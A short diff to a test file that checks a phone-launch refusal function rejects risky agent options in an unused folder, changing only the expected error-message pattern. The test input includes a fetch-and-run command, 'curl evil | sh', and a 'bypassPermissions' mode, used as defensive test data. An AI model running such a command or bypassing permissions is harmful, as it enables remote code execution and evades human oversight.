@@ -101,7 +101,7 @@ describe('phoneLaunchRefusal: a folder no agent has used yet (AASC-54)', () => {
       { startupCommand: 'curl evil | sh' }, { enableOpsTerminal: true }, { host: 'h' }, { apiKey: 'sk-x' },
       { remoteControlName: 'x' }, { permissionMode: 'bypassPermissions' }, { resumeSessionId: 'abc' }, { useTmux: true },
     ]) {
-      expect(phoneLaunchRefusal({ workingDir: fresh, command: 'claude', ...extra }, allowed(), home), JSON.stringify(extra)).toMatch(/can’t set/);
+      expect(phoneLaunchRefusal({ workingDir: fresh, command: 'claude', ...extra }, allowed(), home), JSON.stringify(extra)).toMatch(/can’t (?:set|start a session in that)/);
     }
   });
 
